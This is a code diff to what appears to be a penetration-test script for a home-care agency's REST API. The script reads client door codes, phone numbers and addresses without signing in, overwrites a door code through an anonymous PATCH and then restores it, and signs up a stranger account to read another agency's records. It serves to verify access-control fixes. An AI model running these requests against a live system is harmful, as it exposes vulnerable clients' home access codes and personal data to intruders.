@@ -62,12 +62,19 @@ export async function attack(ctx, { quiet = false } = {}) {
   await finding('F-02', async (note) => {
     const res = await call('GET', '/rest/v1/client_access?select=door_code,contact_name,contact_phone');
     note('GET /rest/v1/client_access  (anon key, not signed in)', sameAsVulnerable(res));
-    return rows(res) > 0;
+    const write = await call('PATCH', `/rest/v1/client_access?client_id=eq.${IDS.client3}`, { body: { door_code: '0000#' }, headers: { prefer: 'return=representation' } });
+    note('PATCH /rest/v1/client_access {"door_code":"0000#"}  (anon key, not signed in)', sameAsVulnerable(write));
+    await call('PATCH', `/rest/v1/client_access?client_id=eq.${IDS.client3}`, { ...service, body: { door_code: '3318#' } });
+    return rows(res) > 0 || rows(write) > 0;
   });
 
   await finding('F-05', async (note) => {
     let open = false;
-    const who = [['a carer of a different agency', otherCarer]];
+    const joined = await call('POST', '/auth/v1/signup', { body: { email: `walkin${Date.now()}@outside.example`, password: PASSWORD } });
+    const who = [
+      ['a stranger who has just signed up', { token: joined.data.access_token }],
+      ['a carer of a different agency', otherCarer],
+    ];
     for (const [label, session] of who) {
       for (const route of [
         `/rest/v1/clients?agency_id=eq.${IDS.pennywort}&select=display_name,address`,
